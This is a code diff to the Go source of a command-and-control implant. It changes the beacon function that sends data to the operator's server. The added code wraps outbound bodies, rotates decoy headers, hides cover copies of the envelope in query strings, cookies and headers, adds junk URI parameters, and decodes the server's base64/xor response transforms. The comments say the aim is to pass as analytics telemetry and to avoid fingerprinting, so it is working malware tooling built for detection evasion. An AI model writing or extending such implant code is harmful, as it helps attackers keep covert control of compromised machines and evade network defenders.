@@ -300,9 +300,10 @@ func sendToC2(idx int, body []byte) []byte {
 	if method == "" {
 		method = "POST"
 	}
-	// Pad the outbound body with length-prefixed random bytes when
-	// ContentLengthJitter is enabled; the enclosed envelope is unchanged.
+	// Apply request-side malleable transforms to the outbound body so the
+	// server can strip them on inbound; the enclosed envelope is unchanged.
 	body = padBeaconBody(body)
+	body = wrapMalleableRequest(body)
 	req, err := http.NewRequest(method, url+beaconURI, bytes.NewReader(body))
 	if err != nil {
 		return nil
@@ -310,7 +311,8 @@ func sendToC2(idx int, body []byte) []byte {
 	// Analytics-mimic baseline in fixed canonical order so every beacon
 	// emits the identical sequence (map iteration order would be a
 	// per-beacon fingerprint): opaque bytes as text/plain POSTed to /collect,
-	// like an analytics telemetry upload.
+	// like an analytics telemetry upload. Profile headers below apply in
+	// sorted-key order and may override any baseline, including Content-Type/UA.
 	req.Header.Set("Content-Type", "text/plain;charset=UTF-8")
 	req.Header.Set("User-Agent", getActiveUserAgentFromConfig())
 	req.Header.Set("Accept", "*/*")
@@ -327,6 +329,65 @@ func sendToC2(idx int, body []byte) []byte {
 		for _, k := range keys {
 			req.Header.Set(k, activeHeaders[k])
 		}
+	}
+	// Request-side malleable headers (e.g. Host/Cookie shaping). These are
+	// benign to the server's JSON parsing; they simply ride along on the request.
+	for _, k := range sortedHeaderKeys(MalleableRequestHeaders) {
+		req.Header.Set(k, MalleableRequestHeaders[k])
+	}
+	// Per-beacon decoy header rotation (v2 request_header_pool): one random
+	// entry per beacon so identical envelopes still vary on the wire. Empty
+	// pool (or only functional entries) is a no-op.
+	if hk, hv, ok := randomPoolHeader(); ok {
+		req.Header.Set(hk, hv)
+	}
+	// v2 placements: encoded cover copies of the envelope at query / cookie /
+	// header locations. The canonical body is unchanged, so servers without
+	// placement config keep working.
+	if MalleablePlacementStr != "" {
+		if q, cookies, ph := buildPlacementValues(body); q != nil || cookies != nil || ph != nil {
+			if len(q) > 0 {
+				u := req.URL.Query()
+				for k, v := range q {
+					u.Set(k, v)
+				}
+				req.URL.RawQuery = u.Encode()
+			}
+			if len(cookies) > 0 {
+				var sb strings.Builder
+				if prev := req.Header.Get("Cookie"); prev != "" {
+					sb.WriteString(prev)
+					if !strings.HasSuffix(prev, ";") {
+						sb.WriteString("; ")
+					}
+				}
+				i := 0
+				for k, v := range cookies {
+					if i > 0 {
+						sb.WriteString("; ")
+					}
+					sb.WriteString(placementEscape(k))
+					sb.WriteString("=")
+					sb.WriteString(placementEscape(v))
+					i++
+				}
+				req.Header.Set("Cookie", sb.String())
+			}
+			for k, v := range ph {
+				if strings.EqualFold(k, "Content-Type") || strings.EqualFold(k, "User-Agent") {
+					continue
+				}
+				req.Header.Set(k, v)
+			}
+		}
+	}
+	// URI jitter: junk query per beacon so identical envelopes still vary on
+	// the wire. Independent of placements; the server ignores unknown params.
+	if JitterURIStr == "true" {
+		u := req.URL.Query()
+		k, v := jitterQueryPair()
+		u.Set(k, v)
+		req.URL.RawQuery = u.Encode()
 	}
 
 	if DomainFront != "" {
@@ -387,6 +448,25 @@ func sendToC2(idx int, body []byte) []byte {
 	if Debug {
 		fmt.Printf("[+] Beacon OK from %s, response %d bytes\n", url, len(data))
 	}
+	// The server's malleable profile may wrap the JSON reply with fixed
+	// prepend/append bytes. Strip them here (HTTP transport only) so the
+	// JSON envelope below parses; binary transports never wrap the frame.
+	data = stripMalleableWrapping(data)
+	// Reverse the server's profile output transforms (e.g. base64+xor) so the
+	// encrypted envelope can be recovered; without this the preset C2 pipeline
+	// is dead for the live agent. Decode order is the reverse of the server's
+	// apply order, which agentApplyTransforms handles when encode=false.
+	if len(malleableRespDecodeSteps) > 0 {
+		if dec, err := agentApplyTransforms(data, malleableRespDecodeSteps, false); err == nil {
+			data = dec
+		} else {
+			if Debug {
+				fmt.Printf("[!] malleable response decode failed: %v\n", err)
+			}
+			// Treat as transport failure so backoff/failover logic kicks in.
+			return nil
+		}
+	}
 	// A 200 is not automatically a beacon response: captive portals, proxies
 	// and misconfigured front ends answer with HTML. Returning that body made
 	// the caller clear the failure counter and drop the pending task results.
@@ -398,6 +478,61 @@ func sendToC2(idx int, body []byte) []byte {
 	}
 	lastHTTPRetryDeadline.Store(0)
 	return data
+}
+
+// stripMalleableWrapping removes the configured malleable prepend/append
+// padding from an HTTP beacon response body. The server prepends/appends the
+// exact strings configured in its malleable profile; stripping must be
+// symmetrical or the JSON decoder rejects the reply.
+func stripMalleableWrapping(data []byte) []byte {
+	switch {
+	case MalleablePrepend == "" && MalleableAppend == "":
+		return data
+	case MalleablePrepend == "":
+		return bytes.TrimSuffix(data, []byte(MalleableAppend))
+	case MalleableAppend == "":
+		return bytes.TrimPrefix(data, []byte(MalleablePrepend))
+	default:
+		data = bytes.TrimPrefix(data, []byte(MalleablePrepend))
+		return bytes.TrimSuffix(data, []byte(MalleableAppend))
+	}
+}
+
+// wrapMalleableResponse applies the response-side malleable prepend/append so a
+// raw (non-HTTP) link — a team-server TCP listener or a P2P parent→child reply
+// — carries the same cover as the HTTP transport. It is the inverse of
+// stripMalleableWrapping and a no-op when nothing is configured, keeping the
+// framing backward-compatible for links that do not use a profile.
+func wrapMalleableResponse(body []byte) []byte {
+	switch {
+	case MalleablePrepend == "" && MalleableAppend == "":
+		return body
+	case MalleablePrepend == "":
+		return append(body, []byte(MalleableAppend)...)
+	case MalleableAppend == "":
+		return append([]byte(MalleablePrepend), body...)
+	default:
+		out := append([]byte(MalleablePrepend), body...)
+		return append(out, []byte(MalleableAppend)...)
+	}
+}
+
+// wrapMalleableRequest applies the request-side malleable transforms
+// (prepend/append) to the agent's OUTGOING beacon body. The server strips this
+// wrapping on inbound (stripMalleableRequest), so the JSON envelope it encloses
+// is delivered unchanged. Binary/length-prefixed transports do not call this.
+func wrapMalleableRequest(body []byte) []byte {
+	switch {
+	case MalleableRequestPrepend == "" && MalleableRequestAppend == "":
+		return body
+	case MalleableRequestPrepend == "":
+		return append(body, []byte(MalleableRequestAppend)...)
+	case MalleableRequestAppend == "":
+		return append([]byte(MalleableRequestPrepend), body...)
+	default:
+		out := append([]byte(MalleableRequestPrepend), body...)
+		return append(out, []byte(MalleableRequestAppend)...)
+	}
 }
 
 func sendBeacon(body []byte) []byte {
@@ -451,7 +586,9 @@ func sendTCPBeaconAt(raw, addr, scheme string, body []byte) []byte {
 	if err != nil {
 		return nil
 	}
-	return rbuf
+	// Mirror the HTTP transport: strip any malleable prepend/append cover the
+	// server wrapped around the raw frame so the enclosed envelope parses.
+	return stripMalleableWrapping(rbuf)
 }
 
 // tryResync applies a server resync signal: a plaintext, MAC-signed envelope
